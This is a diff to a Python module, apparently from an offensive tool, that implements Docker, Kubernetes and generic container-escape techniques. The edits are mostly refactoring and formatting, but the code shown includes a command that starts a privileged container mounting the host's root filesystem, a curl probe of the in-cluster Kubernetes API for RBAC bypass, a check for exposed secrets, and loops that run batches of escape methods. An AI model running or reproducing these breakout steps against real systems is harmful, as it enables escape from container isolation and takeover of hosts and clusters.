@@ -8,12 +8,10 @@ Covers Docker, Kubernetes, and generic container breakout scenarios.
 """
 
 import subprocess
-import os
+from modules import safe_exec
 import sys
 import json
-import shlex
-import tempfile
-from typing import Optional, Dict, Any, List, Tuple
+from typing import Dict, Any, List
 
 
 class ContainerEscape:
@@ -40,13 +38,7 @@ class ContainerEscape:
             Command output string or error message
         """
         try:
-            result = subprocess.run(
-                cmd,
-                shell=True,
-                capture_output=True,
-                text=True,
-                timeout=timeout
-            )
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             output = ""
             if result.stdout:
                 output += result.stdout
@@ -120,9 +112,9 @@ class ContainerEscape:
             output_parts.append("[*] Attempting to create privileged escape container...")
 
             escape_cmd = (
-                f'docker run -d --name blacksentinel_escape '
-                f'--privileged -v /:/host '
-                f'alpine:latest sleep infinity'
+                'docker run -d --name blacksentinel_escape '
+                '--privileged -v /:/host '
+                'alpine:latest sleep infinity'
             )
             result = self.run_command(escape_cmd, timeout=60)
             output_parts.append(f"[*] Container creation: {result}")
@@ -1232,8 +1224,7 @@ class ContainerEscape:
             output_parts.append("[*] Checking for RBAC bypass...")
             rbac_check = self.run_command(
                 "curl -sk https://kubernetes.default.svc:443/apis/rbac.authorization.k8s.io/v1/clusterroles 2>/dev/null | head -10",
-                timeout=15
-            )
+                timeout=15)
             output_parts.append(f"[*] Cluster roles:\n{rbac_check}")
 
             output_parts.append("[*] Checking for exposed secrets...")
@@ -2076,13 +2067,13 @@ class ContainerEscape:
             ]
 
             for method_name in docker_methods:
-                output_parts.append(f"\n{'='*60}")
+                output_parts.append(f"\n{'=' * 60}")
                 output_parts.append(f"[*] Running {method_name}...")
                 method = getattr(self, method_name)
                 result = method()
                 output_parts.append(result)
 
-            output_parts.append(f"\n{'='*60}")
+            output_parts.append(f"\n{'=' * 60}")
             output_parts.append(f"[*] Completed {len(docker_methods)} Docker escape techniques")
 
             self._log_result(technique, "\n".join(output_parts))
@@ -2121,13 +2112,13 @@ class ContainerEscape:
             ]
 
             for method_name in k8s_methods:
-                output_parts.append(f"\n{'='*60}")
+                output_parts.append(f"\n{'=' * 60}")
                 output_parts.append(f"[*] Running {method_name}...")
                 method = getattr(self, method_name)
                 result = method()
                 output_parts.append(result)
 
-            output_parts.append(f"\n{'='*60}")
+            output_parts.append(f"\n{'=' * 60}")
             output_parts.append(f"[*] Completed {len(k8s_methods)} Kubernetes escape techniques")
 
             self._log_result(technique, "\n".join(output_parts))
@@ -2160,13 +2151,13 @@ class ContainerEscape:
             ]
 
             for method_name in breakout_methods:
-                output_parts.append(f"\n{'='*60}")
+                output_parts.append(f"\n{'=' * 60}")
                 output_parts.append(f"[*] Running {method_name}...")
                 method = getattr(self, method_name)
                 result = method()
                 output_parts.append(result)
 
-            output_parts.append(f"\n{'='*60}")
+            output_parts.append(f"\n{'=' * 60}")
             output_parts.append(f"[*] Completed {len(breakout_methods)} container breakout techniques")
 
             self._log_result(technique, "\n".join(output_parts))
